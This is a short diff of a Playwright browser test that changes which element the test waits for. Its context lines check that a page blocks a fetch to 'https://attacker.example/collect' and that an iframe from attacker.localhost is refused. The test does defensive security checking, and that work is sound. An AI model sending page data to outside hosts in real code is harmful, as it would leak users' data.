@@ -42,7 +42,7 @@ pw.sh run-code "async page => {
   });
   try {
     await page.goto('$WEB/');
-    await page.getByRole('link', { name: 'Lavrio' }).waitFor();
+    await page.getByRole('button', { name: 'Skippers', exact: true }).waitFor();
     const request = await page.evaluate(() => fetch('https://attacker.example/collect').then(() => 'sent', () => 'blocked'));
     const attacked = await page.evaluate(() => window.attacked ?? null);
     if (attacked || request !== 'blocked') throw new Error('an attack ran: script ' + attacked + ', request ' + request);
@@ -97,7 +97,7 @@ pw.sh run-code "async page => {
   });
   try {
     await page.goto('http://attacker.localhost:9/');
-    await page.locator('iframe').contentFrame().getByRole('link', { name: 'Lavrio' }).waitFor();
+    await page.locator('iframe').contentFrame().getByRole('button', { name: 'Skippers', exact: true }).waitFor();
     guarded = true;
     await page.goto('http://attacker.localhost:9/');
     await page.frames()[1].waitForURL(address => address.protocol === 'chrome-error:');
